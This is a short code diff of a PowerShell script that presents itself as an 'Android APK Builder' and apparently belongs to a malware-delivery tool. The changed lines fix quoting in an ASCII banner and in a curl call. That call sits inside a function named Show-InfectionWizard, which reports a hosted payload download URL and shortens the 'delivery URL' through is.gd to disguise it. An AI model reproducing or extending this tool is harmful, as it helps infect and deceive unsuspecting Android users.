@@ -43,7 +43,7 @@ function Write-Banner {
     Write-Host " │     ███████╗██║  ██║██████╔╝      ██║  ██║██║  ██║   ██║   ██████║    │" -ForegroundColor Cyan
     Write-Host " │     ╚══════╝╚═╝  ╚═╝╚═════╝       ╚═╝  ╚═╝╚═╝  ╚═╝   ╚═╝   ╚═════╝    │" -ForegroundColor Cyan
     Write-Host " │                                                                       │" -ForegroundColor Cyan
-    Write-Host " │     ----------> Android APK Builder | v1.6.0 Hardened <----------     │" -ForegroundColor Cyan
+    Write-Host ' │     ----------> Android APK Builder | v1.6.0 Hardened <----------     │' -ForegroundColor Cyan
     Write-Host " │                                                                       │" -ForegroundColor Cyan
     Write-Host " │   The one's who MIND don't matter. The one's who MATTER don't mind.   │" -ForegroundColor Cyan
     Write-Host " │                         DEVELOPED BY K4N3CO                           │" -ForegroundColor Cyan
@@ -332,7 +332,7 @@ function Show-InfectionWizard {
         Write-Host "[✓] Hosted: $downloadUrl" -ForegroundColor Green
 
         Write-Host "[*] Shortening delivery URL..." -ForegroundColor Yellow
-        $short = curl.exe -s --connect-timeout 5 "https://is.gd/create.php?format=simple&url=$downloadUrl" 2>$null
+        $short = curl.exe -s --connect-timeout 5 "https://is.gd/create.php?format=simple`&url=$downloadUrl" 2>$null
         if ($short -like "http*") {
             $downloadUrl = $short
             Write-Host "[✓] Shortened: $downloadUrl" -ForegroundColor Green
